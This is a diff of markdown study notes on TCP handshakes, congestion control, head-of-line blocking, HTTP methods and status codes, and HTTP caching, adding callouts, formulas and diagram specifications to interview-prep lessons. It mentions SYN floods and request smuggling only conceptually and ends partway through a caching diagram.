+> [!TLDR]
+> TCP turns lossy, reordering IP into a reliable, ordered byte stream using sequence numbers, cumulative ACKs, and retransmission. A 3-way handshake syncs initial sequence numbers; a 4-way teardown closes each direction separately, and the side that closes first waits in TIME_WAIT. Flow control (the receive window) stops a fast sender from drowning a slow receiver.
+
 ## The problem
 
 IP is best effort: packets can be lost, duplicated, reordered, or corrupted, and the receiver may be too slow to keep up. Applications want something far simpler: a reliable, ordered stream of bytes, like reading a file. TCP builds that illusion on top of an unreliable network.
 
 ## Analogy
 
-Sending a book by post, one numbered page per envelope. The receiver sends back "I have everything up to page 41". Missing pages are resent; duplicates are discarded; pages are reassembled in order. The receiver also says "my desk only has room for 10 more pages", so you do not bury them.
+> [!ANALOGY] A book by post
+> Sending a book by post, one numbered page per envelope. The receiver sends back "I have everything up to page 41". Missing pages are resent; duplicates are discarded; pages are reassembled in order. The receiver also says "my desk only has room for 10 more pages", so you do not bury them.
 
 ## The TCP header (what matters)
 
@@ -874,9 +1292,20 @@ Client (CLOSED)                                   Server (LISTEN)
   | -- ACK, seq=1001, ack=5001 -------------------> |   both ESTABLISHED
 ```
 
-The initial sequence numbers (1000, 5000 here) are random, which makes it hard for attackers to inject spoofed segments and avoids confusion with old connections. SYN and FIN each consume one sequence number, which is why the ACK is ISN + 1.
+```diagram
+{"type":"sequence","title":"Three-way handshake with states","actors":["Client","Server"],"gap":260,"reveal":true,"messages":[
+ {"note":"Client CLOSED, server LISTEN","over":["Client","Server"],"why":"The server has called listen(); the client calls connect()."},
+ {"from":"Client","to":"Server","label":"SYN  seq=1000","why":"Client → SYN_SENT. It picks a random ISN (1000 here) and offers options: MSS, window scale, SACK, timestamps."},
+ {"from":"Server","to":"Client","label":"SYN+ACK  seq=5000, ack=1001","why":"Server → SYN_RCVD. ack=1001 because the SYN consumed one sequence number. It sends its own random ISN 5000."},
+ {"from":"Client","to":"Server","label":"ACK  seq=1001, ack=5001","hl":true,"why":"Client → ESTABLISHED. This proves the client received the server's ISN, so both directions are confirmed."},
+ {"note":"Both ESTABLISHED: 1 RTT spent, data may flow","over":["Client","Server"],"why":"The client may even piggyback data on this ACK. accept() now returns on the server."}]}
+```
 
-Why three, not two? With two messages the server could not know the client received its sequence number. The third message confirms both directions. It also protects against a delayed duplicate SYN from an old connection creating a bogus connection: the client would reject the unexpected SYN-ACK with an RST.
+> [!KEY] Random ISNs
+> The initial sequence numbers (1000, 5000 here) are random, which makes it hard for attackers to inject spoofed segments and avoids confusion with old connections. SYN and FIN each consume one sequence number, which is why the ACK is ISN + 1.
+
+> [!WHY] Why three, not two?
+> With two messages the server could not know the client received its sequence number. The third message confirms both directions. It also protects against a delayed duplicate SYN from an old connection creating a bogus connection: the client would reject the unexpected SYN-ACK with an RST.
 
 ## Worked example: sequence and ACK numbers
 
@@ -902,13 +1331,27 @@ Sender's view of the byte stream:
 The window slides right as ACKs arrive.
 ```
 
+```diagram
+{"type":"array","title":"Sliding window, rwnd = 4 segments","rows":[{"label":"segment","cells":[1,2,3,4,5,6,7,8,9,10]}],
+ "steps":[
+  {"rows":[{"label":"segment","cells":[1,2,3,4,5,6,7,8,9,10],"hl":[0,1,2,3]}],"window":{"row":0,"from":0,"to":3,"label":"in flight (4)"},"note":"Sender fills the window: segments 1-4 sent, none acked yet. It must stop."},
+  {"rows":[{"label":"segment","cells":[1,2,3,4,5,6,7,8,9,10],"ok":[0,1],"hl":[2,3,4,5]}],"window":{"row":0,"from":2,"to":5,"label":"in flight (4)"},"note":"ACK for 1-2 arrives: the window slides right by 2, so 5 and 6 may go."},
+  {"rows":[{"label":"segment","cells":[1,2,3,4,5,6,7,8,9,10],"ok":[0,1],"bad":[2],"hl":[3,4,5]}],"window":{"row":0,"from":2,"to":5,"label":"stuck on 3"},"note":"Segment 3 is lost. Cumulative ACKs stay at 'next = 3', so the window cannot slide even though 4-6 arrived."},
+  {"rows":[{"label":"segment","cells":[1,2,3,4,5,6,7,8,9,10],"ok":[0,1,2,3,4,5],"hl":[6,7,8,9]}],"window":{"row":0,"from":6,"to":9,"label":"in flight (4)"},"note":"3 duplicate ACKs trigger fast retransmit of 3; one ACK then covers 3-6 and the window jumps to 7-10."},
+  {"rows":[{"label":"segment","cells":[1,2,3,4,5,6,7,8,9,10],"ok":[0,1,2,3,4,5],"dim":[6,7,8,9]}],"window":{"row":0,"from":6,"to":6,"label":"rwnd = 0"},"note":"If the receiving app stops reading, rwnd drops to 0: the sender pauses and sends persist probes."}]}
+```
+
 If the application stops reading, the buffer fills and rwnd drops to 0. The sender stops and periodically sends a tiny probe (persist timer) to learn when space frees up.
 
-The 16-bit window field caps at 65,535 bytes. The window scale option (negotiated in the SYN) multiplies it by up to 2^14, allowing windows near 1 GB.
+The 16-bit window field caps at 65,535 bytes. The window scale option (negotiated in the SYN) multiplies it by up to \( 2^{14} \), allowing windows near 1 GB.
 
 ## Why window size limits throughput
 
-Throughput is at most window / RTT. The bandwidth-delay product (BDP) is the amount of data that must be in flight to fill the pipe.
+$$
+\text{throughput} \le \frac{\text{window}}{\text{RTT}}, \qquad \text{BDP} = \text{bandwidth} \times \text{RTT}
+$$
+
+Throughput can never exceed one window per round trip, because the sender must wait for ACKs before sending more. The bandwidth-delay product (BDP) is the amount of data that must be in flight to fill the pipe.
 
 Example: 100 Mbps link with 100 ms RTT. BDP = 100 Mbps x 0.1 s = 10 Mb = 1.25 MB. With an unscaled 64 KB window, max throughput is 64 KB / 0.1 s, about 5.2 Mbps, only 5% of the link. Window scaling fixes this.
 
@@ -926,6 +1369,16 @@ Active closer (A)                      Passive closer (B)
   |  A waits 2 x MSL, then CLOSED            |
 ```
 
+```diagram
+{"type":"sequence","title":"Teardown and TIME_WAIT","actors":["A (closes first)","B"],"gap":260,"reveal":true,"messages":[
+ {"from":"A (closes first)","to":"B","label":"FIN","why":"A's app called close(). A → FIN_WAIT_1. A will send no more data."},
+ {"from":"B","to":"A (closes first)","label":"ACK","why":"B → CLOSE_WAIT, A → FIN_WAIT_2. B's kernel acked, but B's app must still call close()."},
+ {"from":"B","to":"A (closes first)","label":"data… (half-close)","style":"dashed","why":"B may keep sending: each direction closes independently."},
+ {"from":"B","to":"A (closes first)","label":"FIN","why":"B's app calls close(). B → LAST_ACK."},
+ {"from":"A (closes first)","to":"B","label":"ACK","hl":true,"why":"A → TIME_WAIT; B → CLOSED on receipt. If this ACK is lost, B resends FIN and A must still be there to answer."},
+ {"note":"A waits 2 × MSL (60 s on Linux), then CLOSED","over":["A (closes first)"],"why":"Lets stray old segments of this 5-tuple die before the tuple can be reused."}]}
+```
+
 The ACK and FIN from B can be combined into one segment when B has nothing left to send. RST is the abrupt alternative: "this connection is dead", sent for example when a SYN hits a port with no listener.
 
 ## TIME_WAIT
@@ -935,9 +1388,11 @@ The side that closes first sits in TIME_WAIT for 2 x MSL (maximum segment lifeti
 1. If the final ACK is lost, B retransmits its FIN. A must still be around to re-ACK it; otherwise A would reply with RST.
 2. Old delayed segments from this connection must die out before the same 5-tuple can be reused, so they cannot corrupt a new connection.
 
-The practical problem: a client or proxy that opens and closes many short connections to the same server accumulates thousands of TIME_WAIT sockets and can run out of ephemeral ports. Fixes: reuse connections (keep-alive, connection pools), let the server close instead (moves TIME_WAIT there), widen the ephemeral range, or enable `tcp_tw_reuse` for outgoing connections.
+> [!PITFALL] Too many TIME_WAIT sockets
+> A client or proxy that opens and closes many short connections to the same server accumulates thousands of TIME_WAIT sockets and can run out of ephemeral ports. Fixes: reuse connections (keep-alive, connection pools), let the server close instead (moves TIME_WAIT there), widen the ephemeral range, or enable `tcp_tw_reuse` for outgoing connections.
 
-Many sockets in CLOSE_WAIT is different: it means the peer closed but your application never called `close()`. That is a bug in your code, usually a leaked connection.
+> [!PITFALL] CLOSE_WAIT is your bug
+> Many sockets in CLOSE_WAIT is different: it means the peer closed but your application never called `close()`. That is a bug in your code, usually a leaked connection.
 
 ## SYN flood
 
@@ -945,13 +1400,32 @@ An attacker sends many SYNs with spoofed source addresses and never completes th
 
 ## Pitfalls
 
-- Confusing flow control (receiver's buffer, rwnd) with congestion control (network capacity, cwnd).
-- Thinking TIME_WAIT is on the server. It is on whichever side sends the first FIN.
-- Assuming TCP guarantees delivery to the remote application. A successful `send()` only means data entered your kernel buffer.
+> [!PITFALL] Flow vs congestion control
+> Confusing flow control (receiver's buffer, rwnd) with congestion control (network capacity, cwnd).
+
+> [!PITFALL] TIME_WAIT location
+> Thinking TIME_WAIT is on the server. It is on whichever side sends the first FIN.
+
+> [!PITFALL] send() success is not delivery
+> Assuming TCP guarantees delivery to the remote application. A successful `send()` only means data entered your kernel buffer.
+
+> [!DEEP] What kernel engineers know about TCP
+> - **Nagle + delayed ACK**: Nagle's algorithm holds back small writes while data is unacknowledged; the receiver's delayed ACK waits up to ~40 ms (Linux) or 200 ms hoping to piggyback. Together a write-write-read pattern stalls ~40 ms per request. Latency-sensitive apps set `TCP_NODELAY` (most HTTP clients, Redis, gRPC do).
+> - **Loss detection today**: Linux uses RACK-TLP (RFC 8985), which marks a segment lost when a later-sent segment is acked and a reordering window has passed (time-based, not "3 dup ACKs"), plus a tail loss probe so a lost last segment does not wait for a full RTO. The minimum RTO is 200 ms on Linux (RFC 6298 recommends 1 s).
+> - **TCP Fast Open (RFC 7413)**: a cookie from an earlier connection lets the client put data in the SYN, saving 1 RTT; middlebox interference limited deployment, and TLS 1.3 / QUIC 0-RTT took over that role.
+> - **ISN generation (RFC 6528)**: ISN = a 4 µs clock + a keyed hash of the 4-tuple, so ISNs are unpredictable yet increase for the same tuple.
+> - **`tcp_tw_recycle`** used per-host timestamps to kill TIME_WAIT early; it broke clients behind NAT (different hosts, one IP, unrelated timestamps) and was removed in Linux 4.12. `tcp_tw_reuse` is safe because it applies only to outgoing connections and relies on timestamps per connection.
+> - **SO_LINGER with timeout 0** makes `close()` send RST instead of FIN, skipping TIME_WAIT; it discards unsent data and should be a last resort.
 
 ### Interview angle
 
-Draw the handshake and teardown with states. Explain why three messages, why TIME_WAIT exists, and what CLOSE_WAIT build-up means. Production follow-up: "your service has 30,000 TIME_WAIT sockets, what do you do?" Answer with connection pooling and keep-alive first.
+> [!INTERVIEW]
+> Draw the handshake and teardown with states. Explain why three messages, why TIME_WAIT exists, and what CLOSE_WAIT build-up means. Production follow-up: "your service has 30,000 TIME_WAIT sockets, what do you do?" Answer with connection pooling and keep-alive first.
+
+> [!REMEMBER]
+> - SYN (x) → SYN-ACK (y, ack x+1) → ACK (y+1); SYN and FIN each consume one sequence number.
+> - Active closer gets TIME_WAIT (2 × MSL); CLOSE_WAIT pile-up means your app forgot close().
+> - Throughput ≤ window / RTT; flow control (rwnd) protects the receiver.
 
 ### Check yourself
 - Client ISN is 300 and server ISN is 900. What are seq and ack in the SYN-ACK and final ACK? :: SYN-ACK: seq=900, ack=301. Final ACK: seq=301, ack=901.
@@ -973,15 +1447,20 @@ Draw the handshake and teardown with states. Explain why three messages, why TIM
 # TCP congestion control and head-of-line blocking
 <!-- mins: 10 | tags: networks, tcp, congestion-control, hol-blocking -->
 
+> [!TLDR]
+> Congestion control keeps senders from overloading the routers in between: each sender keeps a congestion window (cwnd), grows it exponentially in slow start, then linearly, and cuts it on loss (AIMD), producing the sawtooth. Modern stacks use CUBIC or BBR. Because TCP delivers strictly in order, one lost segment stalls everything behind it: head-of-line blocking, the reason HTTP/3 moved to QUIC.
+
 ## The problem
 
 Flow control stops a sender from overwhelming the receiver. But the network in between can also be overwhelmed: a router with a full queue drops packets. If every sender kept blasting, everyone would retransmit, queues would stay full, and useful throughput would collapse. This happened on the 1980s internet (congestion collapse).
 
-Congestion control makes each sender probe for available capacity and back off when it detects congestion, so many flows share a bottleneck fairly.
+> [!KEY]
+> Congestion control makes each sender probe for available capacity and back off when it detects congestion, so many flows share a bottleneck fairly.
 
 ## Analogy
 
-Merging onto a highway with no traffic report. You accelerate quickly while the road looks empty, then ease up gently, and when you see brake lights (loss) you slow down sharply.
+> [!ANALOGY] Merging onto a highway
+> Merging onto a highway with no traffic report. You accelerate quickly while the road looks empty, then ease up gently, and when you see brake lights (loss) you slow down sharply.
 
 ## The congestion window
 
@@ -1023,7 +1502,22 @@ cwnd:  1  2  4  8  16  17  18  19  20   10  11  12
 If it had been a timeout instead: ssthresh = 10, cwnd = 1, slow start again.
 ```
 
+```diagram
+{"type":"plot","title":"cwnd per RTT (ssthresh = 16, loss at RTT 9)","x":[1,15],"y":[0,22],"xlabel":"RTT","ylabel":"cwnd (MSS)","series":[
+ {"label":"Reno: 3 dup ACKs","kind":"line","points":[[1,1],[2,2],[3,4],[4,8],[5,16],[6,17],[7,18],[8,19],[9,20],[10,10],[11,11],[12,12],[13,13],[14,14],[15,15]]},
+ {"label":"Timeout","kind":"line","style":"dashed","points":[[9,20],[10,1],[11,2],[12,4],[13,8],[14,10],[15,11]]}],
+ "marks":[{"y":16,"label":"ssthresh 16"},{"y":10,"label":"new ssthresh 10"},{"at":[9,20],"label":"loss"}],
+ "caption":"Exponential to ssthresh, linear after; dup ACKs halve cwnd, a timeout restarts slow start from 1."}
+```
+
 Plotting cwnd over time gives the famous sawtooth.
+
+```diagram
+{"type":"plot","title":"AIMD sawtooth in steady state","x":[0,40],"y":[0,24],"xlabel":"RTT","ylabel":"cwnd","series":[
+ {"label":"cwnd","fn":"10 + (x % 10)"}],
+ "marks":[{"y":20,"label":"capacity + queue"}],
+ "caption":"Add 1 per RTT, halve on loss: average utilisation is about 75% of the peak for one Reno flow."}
+```
 
 ## Modern algorithms
 
@@ -1032,13 +1526,21 @@ Plotting cwnd over time gives the famous sawtooth.
 
 ## Why short connections are slow
 
-A new connection starts in slow start, so a small API call finishes before cwnd grows. A 1 MB transfer at 10 MSS initial window needs several RTTs just to ramp up. This is a big reason to reuse connections (keep-alive, HTTP/2) rather than open new ones.
+> [!KEY]
+> A new connection starts in slow start, so a small API call finishes before cwnd grows. A 1 MB transfer at 10 MSS initial window needs several RTTs just to ramp up. This is a big reason to reuse connections (keep-alive, HTTP/2) rather than open new ones.
 
 ## Head-of-line (HOL) blocking
 
 TCP delivers bytes strictly in order. If segment 5 is lost, segments 6 to 50 may already sit in the receiver's buffer, but the application cannot read any of them until 5 is retransmitted, at least one extra RTT.
 
-This matters when unrelated data shares one connection. In HTTP/2, many requests are multiplexed on one TCP connection; one lost packet belonging to an image stalls the CSS and JSON streams too. HTTP/3 over QUIC fixes this by doing per-stream ordering on top of UDP.
+```diagram
+{"type":"array","title":"Receiver buffer: segment 5 lost","rows":[{"label":"segment","cells":[1,2,3,4,5,6,7,8,9,10],"ok":[0,1,2,3],"bad":[4],"dim":[5,6,7,8,9]}],
+ "pointers":[{"at":4,"label":"app blocked here"}],
+ "caption":"6-10 have arrived but are invisible to the app: in-order delivery turns one loss into a stall for everything behind it."}
+```
+
+> [!KEY]
+> This matters when unrelated data shares one connection. In HTTP/2, many requests are multiplexed on one TCP connection; one lost packet belonging to an image stalls the CSS and JSON streams too. HTTP/3 over QUIC fixes this by doing per-stream ordering on top of UDP.
 
 There is also HTTP-level HOL blocking in HTTP/1.1: responses on one connection must come back in request order, so a slow response blocks the ones behind it.
 
@@ -1050,13 +1552,41 @@ Combined with delayed ACKs (the receiver waits up to about 40 to 200 ms hoping t
 
 ## Pitfalls
 
-- Treating slow start as slow: it is exponential growth; it is "slow" only relative to blasting the full window at once.
-- Mixing up the two windows: rwnd is the receiver's limit, cwnd the network's.
-- Assuming HTTP/2 eliminates all HOL blocking. It removes HTTP-level HOL but keeps TCP-level HOL.
+> [!PITFALL] "Slow start is slow"
+> Treating slow start as slow: it is exponential growth; it is "slow" only relative to blasting the full window at once.
+
+> [!PITFALL] Two windows
+> Mixing up the two windows: rwnd is the receiver's limit, cwnd the network's.
+
+> [!PITFALL] HTTP/2 and HOL
+> Assuming HTTP/2 eliminates all HOL blocking. It removes HTTP-level HOL but keeps TCP-level HOL.
+
+> [!DEEP] CUBIC vs BBR, and the maths behind loss-based TCP
+> **Why Reno is too slow on fat pipes.** The Mathis et al. (1997) model gives steady-state Reno throughput
+>
+> $$ \text{throughput} \approx \frac{\text{MSS}}{\text{RTT}} \cdot \frac{1.22}{\sqrt{p}} $$
+>
+> where \( p \) is the packet loss rate. To fill 10 Gbps at 100 ms RTT with 1460-byte segments you would need a loss rate around \( 2 \times 10^{-10} \), and after one loss Reno needs tens of thousands of RTTs (over an hour) to climb back.
+>
+> **CUBIC** (Ha, Rhee, Xu 2008; RFC 9438) sets the window as a function of time since the last loss:
+>
+> $$ W(t) = C\,(t - K)^3 + W_{\max}, \qquad K = \sqrt[3]{\frac{W_{\max}\,\beta}{C}} $$
+>
+> \( W_{\max} \) is the window at the last loss, \( \beta = 0.3 \) the decrease fraction (cut to 70%), \( C = 0.4 \) a scaling constant, and \( K \) the time to return to \( W_{\max} \). The curve rises fast, flattens near the old maximum (cautious where loss happened), then probes upward again. Being time-based, it is fairer between flows with different RTTs than Reno.
+>
+> **BBR** (Cardwell et al., Google, 2016) is model-based: it estimates bottleneck bandwidth (max delivery rate over a window) and RTprop (min RTT), paces at that rate and keeps about one BDP in flight. Loss-based algorithms fill router buffers until they overflow (bufferbloat: seconds of queueing on home routers); BBR aims to keep queues near empty and does well on lossy links (Google reported large YouTube and B4 gains). BBRv1 could be unfair to CUBIC flows and cause high retransmissions with shallow buffers; BBRv2/v3 add loss and ECN as signals.
+>
+> **ECN and L4S**: routers can mark packets (Congestion Experienced) instead of dropping them; with L4S (RFC 9330) and scalable controllers like DCTCP/Prague, marks come early and often so queues stay at around a millisecond. Data centres widely use DCTCP.
 
 ### Interview angle
 
-Expect "explain TCP congestion control" or "flow control vs congestion control". Walk through slow start, congestion avoidance, and the two loss reactions, then mention CUBIC and BBR. The link from TCP HOL blocking to HTTP/3 is a favourite follow-up.
+> [!INTERVIEW]
+> Expect "explain TCP congestion control" or "flow control vs congestion control". Walk through slow start, congestion avoidance, and the two loss reactions, then mention CUBIC and BBR. The link from TCP HOL blocking to HTTP/3 is a favourite follow-up.
+
+> [!REMEMBER]
+> - Sender limit = min(cwnd, rwnd); cwnd is the sender's private guess about the network.
+> - Slow start doubles per RTT up to ssthresh; then +1 MSS per RTT; dup ACKs halve, timeout resets to 1.
+> - In-order delivery means one loss stalls every byte behind it (TCP HOL), even across HTTP/2 streams.
 
 ### Check yourself
 - What is the difference between flow control and congestion control? :: Flow control protects the receiver using rwnd; congestion control protects the network using cwnd; the sender uses min(cwnd, rwnd).
@@ -1078,11 +1608,26 @@ Expect "explain TCP congestion control" or "flow control vs congestion control".
 # HTTP/1.1: requests, methods, status codes, headers
 <!-- mins: 12 | tags: networks, http, rest, status-codes, idempotency -->
 
+> [!TLDR]
+> HTTP gives meaning to TCP's byte stream: a request (method, target, headers, optional body) and a response (status code, headers, body). Methods carry contracts: safe ones don't change state, idempotent ones can be retried. Status code families (2xx/3xx/4xx/5xx) and a handful of headers carry most of the protocol's power. HTTP is stateless; cookies or tokens carry state.
+
 ## The problem
 
 TCP gives you a byte stream; it says nothing about what the bytes mean. HTTP is the agreed language for "give me this resource" and "here it is", so any browser can talk to any server. It is text-based in HTTP/1.1, which makes it easy to read and debug.
 
 ## Request anatomy
+
+```diagram
+{"type":"stack","title":"An HTTP/1.1 request, top to bottom","layers":[
+ {"label":"POST /api/orders HTTP/1.1","sub":"method, target, version","tag":"line","hl":true},
+ {"label":"Host: shop.example.com","sub":"mandatory","tag":"hdr"},
+ {"label":"Content-Type: application/json","sub":"body format","tag":"hdr"},
+ {"label":"Content-Length: 27","sub":"where body ends","tag":"hdr"},
+ {"label":"Authorization: Bearer eyJ…","sub":"who","tag":"hdr"},
+ {"label":"(empty line: CRLF)","sub":"end of headers","tag":"","h":26},
+ {"label":"{\"item\":\"book\",\"qty\":2}","sub":"27 bytes","tag":"body"}],
+ "side":[{"label":"Headers","from":1,"to":4}]}
+```
 
 ```text
 POST /api/orders HTTP/1.1            <- request line: method, target, version
@@ -1107,7 +1652,8 @@ Content-Length: 31
 
 Lines end with CRLF. The `Host` header is mandatory in HTTP/1.1; it is what lets one IP serve many websites (virtual hosting).
 
-How does the receiver know where the body ends? Either `Content-Length: N`, or `Transfer-Encoding: chunked`, where the body is sent in size-prefixed chunks ending with a zero-length chunk (used when the size is not known in advance, such as streaming).
+> [!KEY] Where does the body end?
+> Either `Content-Length: N`, or `Transfer-Encoding: chunked`, where the body is sent in size-prefixed chunks ending with a zero-length chunk (used when the size is not known in advance, such as streaming).
 
 ## Methods, safety, and idempotency
 
@@ -1123,11 +1669,31 @@ Safe: the request does not change server state (read-only). Idempotent: making t
 | PATCH | Partially modify | No | Not guaranteed | Yes |
 | DELETE | Remove | No | Yes | Usually no |
 
-Why idempotency matters: networks fail mid-request. If a client times out on a PUT, it can safely retry. Retrying a POST might create two orders or charge a card twice. Payment APIs solve this with an `Idempotency-Key` header: the server stores the result per key and returns the same result on retries.
+> [!KEY] Why idempotency matters
+> Networks fail mid-request. If a client times out on a PUT, it can safely retry. Retrying a POST might create two orders or charge a card twice. Payment APIs solve this with an `Idempotency-Key` header: the server stores the result per key and returns the same result on retries.
+
+```diagram
+{"type":"sequence","title":"Retrying a payment safely with an Idempotency-Key","actors":["Client","API","Store"],"gap":180,"reveal":true,"messages":[
+ {"from":"Client","to":"API","label":"POST /charges  Key: k-77","why":"The client generates a unique key per logical operation (e.g. a UUID) and sends it with the request."},
+ {"from":"API","to":"Store","label":"insert key k-77 (unique)","why":"Claiming the key first (unique constraint or lock) stops two concurrent retries from both charging."},
+ {"from":"API","to":"Store","label":"charge + save result","why":"Charge the card and store the response under the key, ideally in the same transaction."},
+ {"from":"API","to":"Client","label":"201 (lost on the way)","style":"dashed","why":"The network drops the response. The client cannot tell whether the charge happened."},
+ {"from":"Client","to":"API","label":"retry POST  Key: k-77","why":"Same key, same body."},
+ {"from":"API","to":"Client","label":"201 (replayed result)","hl":true,"why":"The server finds k-77 and returns the stored response without charging again. Exactly-once effect, at-least-once delivery."}]}
+```
 
 Note that idempotency is about server state, not the response: a second DELETE may return 404 instead of 204, but the state (resource gone) is the same.
 
 ## Status codes by family
+
+```diagram
+{"type":"mindmap","center":"Status codes","branches":[
+ {"label":"1xx info","items":["100 Continue","101 Switching","103 Early Hints"]},
+ {"label":"2xx success","items":["200 OK","201 Created","202 Accepted","204 No Content","206 Partial"]},
+ {"label":"3xx redirect","items":["301 / 308 permanent","302 / 307 temporary","303 See Other","304 Not Modified"]},
+ {"label":"4xx your fault","items":["400, 404, 405","401 who are you?","403 not allowed","409, 422","429 slow down"],"hl":true},
+ {"label":"5xx our fault","items":["500 crash","502 bad upstream","503 overloaded","504 upstream timeout"]}]}
+```
 
 1xx informational:
 - 100 Continue: send the body (used with `Expect: 100-continue`).
@@ -1164,20 +1730,40 @@ But one connection carries one request at a time. Pipelining (sending several re
 
 ## Statelessness
 
-Each HTTP request is self-contained: the server does not need to remember earlier requests to understand this one. This makes horizontal scaling easy, since any server can handle any request.
+> [!KEY]
+> Each HTTP request is self-contained: the server does not need to remember earlier requests to understand this one. This makes horizontal scaling easy, since any server can handle any request.
 
 State that must persist (login, cart) is carried explicitly: cookies with a session ID, or a token in the `Authorization` header, with the real state in a database or cache.
 
 ## Pitfalls
 
-- Using GET for actions that change state. Crawlers, prefetchers, and caches assume GET is safe.
-- Returning 200 with `{"error": ...}` in the body. Monitoring, caches, and clients rely on status codes.
-- Confusing 401 and 403.
-- Treating 502 and 504 as app bugs at the proxy. They usually mean the upstream crashed (502) or was slow (504).
+> [!PITFALL] GET that changes state
+> Using GET for actions that change state. Crawlers, prefetchers, and caches assume GET is safe.
+
+> [!PITFALL] 200 with an error body
+> Returning 200 with `{"error": ...}` in the body. Monitoring, caches, and clients rely on status codes.
+
+> [!PITFALL] 401 vs 403
+> Confusing 401 (not authenticated) and 403 (authenticated, not allowed).
+
+> [!PITFALL] Blaming the proxy
+> Treating 502 and 504 as bugs in the proxy. They usually mean the upstream crashed (502) or was slow (504).
+
+> [!DEEP] Request smuggling and other parser-level sharp edges
+> - **Request smuggling** (Linhart et al. 2005, revived by James Kettle in 2019): if a front-end proxy and a back-end disagree on where a request ends, for example one honours `Content-Length` and the other `Transfer-Encoding: chunked` (CL.TE / TE.CL), an attacker can hide a second request inside the first body. It gets prepended to the next user's request on the shared back-end connection, enabling cache poisoning and session theft. RFC 9112 says a message with both headers must be treated as an error or have `Content-Length` removed; HTTP/2 end to end removes the ambiguity, but HTTP/2 → HTTP/1.1 downgrades at proxies reintroduce it.
+> - **Idempotency keys done right**: store a fingerprint of the request body with the key and reject a reuse with different parameters (422); hold a lock while the first attempt is in flight (return 409 to concurrent duplicates); expire keys after a day or so. There is an IETF draft standardising the `Idempotency-Key` header based on Stripe's design.
+> - **The spec**: HTTP semantics (methods, status codes, headers) were consolidated in RFC 9110 (2022), separate from the wire formats: RFC 9112 (HTTP/1.1), 9113 (HTTP/2), 9114 (HTTP/3). The same semantics ride on all three.
+> - **Header limits**: servers cap request line and header size (often 8-16 KB); oversized cookies produce 431 Request Header Fields Too Large or a bare 400.
 
 ### Interview angle
 
-Expect: "difference between PUT and POST", "PUT vs PATCH", "is DELETE idempotent?", "what does 502 vs 504 mean?", "how do you make a payment POST safe to retry?" (idempotency keys). Knowing 401 vs 403 and 301 vs 302 vs 307/308 cleanly is a quick credibility win.
+> [!INTERVIEW]
+> Expect: "difference between PUT and POST", "PUT vs PATCH", "is DELETE idempotent?", "what does 502 vs 504 mean?", "how do you make a payment POST safe to retry?" (idempotency keys). Knowing 401 vs 403 and 301 vs 302 vs 307/308 cleanly is a quick credibility win.
+
+> [!REMEMBER]
+> - Safe = no state change (GET, HEAD, OPTIONS); idempotent = repeat-safe (plus PUT, DELETE); POST is neither.
+> - 401 = who are you, 403 = not allowed; 502 = bad upstream response, 504 = upstream timeout.
+> - Body ends via Content-Length or chunked encoding; HTTP is stateless, cookies/tokens carry state.
 
 ### Check yourself
 - Which methods are idempotent but not safe? :: PUT and DELETE.
@@ -1199,6 +1785,9 @@ Expect: "difference between PUT and POST", "PUT vs PATCH", "is DELETE idempotent
 # HTTP caching: Cache-Control, ETags, conditional requests, CDNs
 <!-- mins: 10 | tags: networks, http, caching, cdn -->
 
+> [!TLDR]
+> HTTP caching has two mechanisms: freshness (`Cache-Control: max-age`, reuse with zero network traffic) and validation (ETag/Last-Modified with conditional requests answered by a body-less 304). The winning web strategy: fingerprinted static assets cached for a year as `immutable`, `no-cache` HTML, `private` or `no-store` for personal data, and a CDN with a clean cache key.
+
 ## The problem
 
 The fastest request is the one never made. Caching avoids repeating network round trips and server work for data that has not changed. The hard part is correctness: knowing when a cached copy is still valid.
@@ -1210,12 +1799,26 @@ Browser cache  ->  Forward proxy  ->  CDN edge  ->  Reverse proxy  ->  Origin se
  (private)          (shared)          (shared)      (shared)
 ```
 
-A private cache serves one user. A shared cache serves many users, so it must never store personalised responses unless told it is safe.
+> [!KEY] Private vs shared
+> A private cache serves one user. A shared cache serves many users, so it must never store personalised responses unless told it is safe.
 
 ## Two mechanisms: freshness and validation
 
 1. Freshness: the response says how long it can be reused without asking the server. While fresh, the cache serves it with zero network traffic.
 2. Validation: once stale, the cache asks the server "has this changed?". If not, the server sends a tiny 304 Not Modified instead of the full body.
+
+```diagram
+{"type":"flow","title":"Can this cache answer the request?","gap":[180,92],"nodes":[
+ {"id":"q","label":"Request arrives","kind":"actor","col":0,"row":0},
+ {"id":"s","label":"Stored copy?","sub":"no-store → never","col":1,"row":0},
+ {"id":"o","label":"Fetch from origin","kind":"external","col":2,"row":0},
+ {"id":"f","label":"Fresh?","sub":"age < max-age","col":1,"row":1},
+ {"id":"h","label":"Serve from cache","sub":"0 network","col":0,"row":1,"hl":true},
+ {"id":"c","label":"Conditional request","sub":"If-None-Match","col":1,"row":2},
+ {"id":"r","label":"304: reuse body","sub":"or 200: replace","col":2,"row":2}],
+ "edges":[{"from":"q","to":"s"},{"from":"s","to":"o","label":"no"},{"from":"s","to":"f","label":"yes"},{"from":"f","to":"h","label":"yes"},{"from":"f","to":"c","label":"stale or no-cache"},{"from":"c","to":"r"},{"from":"r","to":"h","style":"dashed","bend":30}],
+ "caption":"Freshness skips the network entirely; validation costs a round trip but usually skips the body."}
+```
 
 ## Cache-Control directives
 
@@ -1231,7 +1834,8 @@ A private cache serves one user. A shared cache serves many users, so it must ne
 | `immutable` | Will never change during its freshness; do not revalidate even on reload |
 | `stale-while-revalidate=60` | May serve stale for 60 s while refreshing in the background |
 
-The most common confusion: `no-cache` does not mean "do not cache". It means "always check first". Use `no-store` to forbid storage.
+> [!PITFALL] no-cache is not "do not cache"
+> The most common confusion: `no-cache` does not mean "do not cache". It means "always check first". Use `no-store` to forbid storage.
 
 The older `Expires` header gives an absolute date; `max-age` takes precedence when both exist.
 
@@ -1268,11 +1872,22 @@ A weak ETag (`W/"a1b2c3"`) means "semantically equivalent", for example the same
 
 Step 2 still costs a round trip but saves bandwidth and server rendering.
 
+```diagram
+{"type":"sequence","title":"Revalidation through a CDN","actors":["Browser","CDN edge","Origin"],"gap":170,"reveal":true,"messages":[
+ {"from":"Browser","to":"CDN edge","label":"GET /logo.svg","why":"First visit: the browser has no copy yet."},
+ {"from":"CDN edge","to":"Origin","label":"If-None-Match: \"v7\"","why":"The edge's copy is stale too, so it revalidates instead of refetching."},
+ {"from":"Origin","to":"CDN edge","label":"304, max-age=600","hl":true,"why":"Unchanged: no body, just new freshness. The edge refreshes its copy's age."},
+ {"from":"CDN edge","to":"Browser","label":"200 + body (from edge)","why":"The browser had nothing, so it gets the full body, but from the nearby edge."},
+ {"from":"Browser","to":"CDN edge","label":"GET /logo.svg (2 min later)","why":"Still within the edge's new 600 s of freshness…"},
